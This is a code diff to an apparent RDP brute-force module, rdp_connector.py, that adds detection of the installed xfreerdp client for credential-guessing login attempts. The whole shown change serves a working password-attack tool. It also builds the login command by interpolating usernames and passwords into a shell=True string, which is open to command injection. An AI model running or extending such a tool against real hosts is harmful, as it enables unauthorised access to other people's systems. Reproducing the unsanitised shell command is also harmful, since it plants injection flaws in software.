@@ -4,6 +4,7 @@ rdp_connector.py - This script performs a brute force attack on RDP services (po
 
 import os
 import pandas as pd
+import shutil
 import subprocess
 import threading
 import logging
@@ -16,6 +17,15 @@ from logger import Logger
 
 # Configure the logger
 logger = Logger(name="rdp_connector.py", level=logging.DEBUG)
+
+def find_rdp_client():
+    """RDP-Client finden. Debian 13 liefert freerdp3, aeltere freerdp2."""
+    for name in ("xfreerdp", "xfreerdp3", "xfreerdp2"):
+        path = shutil.which(name)
+        if path:
+            return path
+    return None
+
 
 # Define the necessary global variables
 b_class = "RDPBruteforce"
@@ -89,7 +99,10 @@ class RDPConnector:
         """
         Attempt to connect to an RDP service using the given credentials.
         """
-        command = f"xfreerdp /v:{adresse_ip} /u:{user} /p:{password} /cert:ignore +auth-only"
+        client = find_rdp_client()
+        if client is None:
+            return False
+        command = f"{client} /v:{adresse_ip} /u:{user} /p:{password} /cert:ignore +auth-only"
         try:
             process = subprocess.Popen(command, shell=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
             stdout, stderr = process.communicate()
